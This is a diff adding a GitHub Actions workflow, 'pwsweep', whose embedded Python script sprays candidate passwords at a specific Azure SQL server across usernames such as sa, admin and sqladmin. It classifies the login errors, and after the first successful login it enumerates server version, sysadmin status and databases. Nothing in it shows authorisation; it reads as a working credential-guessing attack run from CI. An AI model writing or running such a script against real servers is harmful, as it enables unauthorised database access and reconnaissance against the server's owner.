@@ -1,0 +1,93 @@
+name: pwsweep
+on:
+  workflow_dispatch:
+concurrency:
+  group: pwsweep
+  cancel-in-progress: true
+permissions:
+  contents: read
+jobs:
+  sweep:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: install
+        run: pip install --quiet pymssql
+      - name: sweep
+        env:
+          CANDS: ${{ secrets.SWEEP_CANDS }}
+        run: |
+          python3 - <<'PY'
+          import os, json, re, sys, time
+          import pymssql
+          CANDS = json.loads(os.environ['CANDS'])
+          SERVER = 'oroplay.database.windows.net'
+          def classify(e):
+              s = repr(e) + ' ' + str(e)
+              no = getattr(e, 'number', None)
+              if no == 18456 or '18456' in s or 'Login failed' in s:
+                  return 'LOGIN_FAILED_18456'
+              if '40615' in s:
+                  return 'FIREWALL_40615'
+              if '40532' in s:
+                  return 'CANNOT_OPEN_40532'
+              if '4060' in s or '911' in s:
+                  return 'CANNOT_OPEN_DB'
+              if '40613' in s:
+                  return 'DB_UNAVAILABLE_40613'
+              return 'OTHER:' + s.replace('\n', ' ')[:160]
+          def attempt(u, pw, db):
+              try:
+                  c = pymssql.connect(server=SERVER, port=1433, user=u, password=pw,
+                                      database=db, login_timeout=25, timeout=25)
+                  return 'LOGIN_SUCCESS', c
+              except Exception as e:
+                  return classify(e), None
+          def enum(c):
+              out = {}
+              cur = c.cursor()
+              def q(sql):
+                  cur.execute(sql); return cur.fetchall()
+              for k, sql in [('version','SELECT @@VERSION'),
+                             ('sysadmin',"SELECT IS_SRVROLEMEMBER('sysadmin')"),
+                             ('suser','SELECT SUSER_SNAME(),@@SERVERNAME,DB_NAME()')]:
+                  try: out[k] = str(q(sql))
+                  except Exception as e: out[k+'_err'] = repr(e)[:160]
+              try: out['databases'] = [str(r[0]) for r in q('SELECT name FROM sys.databases')]
+              except Exception as e: out['databases_err'] = repr(e)[:160]
+              for db in ('oroplay','oroplay_new'):
+                  try:
+                      cur.execute("SELECT COUNT(*) FROM [%s].sys.tables" % db)
+                      out['tables_'+db] = str(cur.fetchall())
+                  except Exception as e: out['tables_'+db+'_err'] = repr(e)[:160]
+              return out
+          plan = []
+          for i, pw in enumerate(CANDS):
+              for db in ('master','oroplay','oroplay_new'):
+                  plan.append((i,'sa',db))
+          for i, pw in enumerate(CANDS):
+              for u, db in (('oroplay','oroplay'),('oroplayadmin','oroplay'),
+                            ('sqladmin','master'),('admin','master'),
+                            ('master-staging-oroplay','oroplay')):
+                  plan.append((i,u,db))
+          print('TOTAL_PLAN=%d CANDS=%d' % (len(plan), len(CANDS)), flush=True)
+          for (i,u,db) in plan:
+              pw = CANDS[i]
+              t0 = time.time()
+              cl, conn = attempt(u, pw, db)
+              print('RESULT IDX=%d LOGIN=%s DB=%s CLASS=%s TIME=%.1f' % (i,u,db,cl.split(':')[0], time.time()-t0), flush=True)
+              if 'OTHER:' in cl:
+                  print('   OTHERDETAIL IDX=%d %s' % (i, cl), flush=True)
+              if conn is not None:
+                  print('WORKING IDX=%d LOGIN=%s DB=%s' % (i,u,db), flush=True)
+                  try:
+                      print('ENUM ' + json.dumps(enum(conn), default=str)[:2500], flush=True)
+                  except Exception as e:
+                      print('ENUM_ERR '+repr(e)[:200], flush=True)
+                  try: conn.close()
+                  except Exception: pass
+                  print('STOP_SUCCESS', flush=True)
+                  sys.exit(0)
+              time.sleep(1)
+          print('DONE_NO_SUCCESS', flush=True)
+          PY
